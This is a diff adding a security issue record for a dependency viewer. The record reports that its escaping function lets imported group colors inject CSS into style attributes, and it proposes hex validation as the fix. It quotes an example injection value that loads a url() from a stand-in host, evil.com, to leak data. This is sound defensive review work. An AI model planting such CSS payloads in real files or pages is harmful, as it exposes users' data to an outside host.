@@ -1,0 +1,57 @@
+---
+id: ISS-205
+type: issue
+title: esc() does not prevent CSS injection through group colors
+status: open
+created: 2026-12-28
+updated: 2026-12-28
+sources: []
+related: ["[[BB-013-viewer]]", "[[CC-004-names-from-scanned-code-are-untrusted]]", "[[CC-010-threat-model]]", "[[QR-007-names-from-scanned-code-cannot-inject-markup]]"]
+tags: [issue]
+severity: major
+kind: gap
+category: requirements
+raised-by: agent
+owner: "[[STK-004-maintainer]]"
+resolved: null
+---
+
+# esc() does not prevent CSS injection through group colors
+
+**What's unresolved.** The viewer's `esc()` function escapes `&`, `<`, `>` and `"` but nothing that
+is special in CSS. Group colors from an imported views file are interpolated into `style` attributes
+(e.g. `style="--gc:${esc(n.color)}"`). A color value like
+`red; background-image: url(https://evil.com/leak?c=` injects arbitrary CSS. Should group colors be
+validated against a strict format?
+
+**Affects.** [[BB-013-viewer]], [[CC-004-names-from-scanned-code-are-untrusted]],
+[[CC-010-threat-model]], [[QR-007-names-from-scanned-code-cannot-inject-markup]].
+
+**Context / evidence.** Found on 2026-12-28 during a security review at commit `f620853`.
+
+In [`viewer/20-data.js:23`](https://github.com/flbaue/depviewer/blob/f620853948137252c2e8fd8532d06b908f80d900/viewer/20-data.js#L23):
+
+```javascript
+const esc = s => String(s).replace(/[&<>"]/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]));
+```
+
+Group colors are used in style attributes in several places, e.g.
+[`viewer/32-rows.js:53`](https://github.com/flbaue/depviewer/blob/f620853948137252c2e8fd8532d06b908f80d900/viewer/32-rows.js#L53):
+
+```javascript
+const rails = n => n.anc.filter(a => a.k === 'group').map((g, i) =>
+  `<i class="rail" style="--gc:${esc(g.color)};left:${i * 6}px" aria-hidden="true"></i>`).join('');
+```
+
+`esc()` does not neutralise `;`, `url(`, or other CSS tokens. A views file imported via
+`⋯ › Import views…` with `"color": "red; background-image: url(https://evil.com/?c="` would inject
+the CSS. The CSP (`default-src 'none'; img-src data:`) limits external loads, but `data:` URIs are
+allowed and CSS can still restructure the page.
+
+**Options.**
+1. Validate group colors against `^#[0-9a-fA-F]{6}$` when loading views and when creating groups.
+   (Recommended: colors are always hex in practice; strict validation kills the injection.)
+2. Sanitise the color by stripping everything except `#[0-9a-fA-F]` characters.
+3. Accept the risk; rely on CSP to limit impact.
+
+**Resolution.** Open.
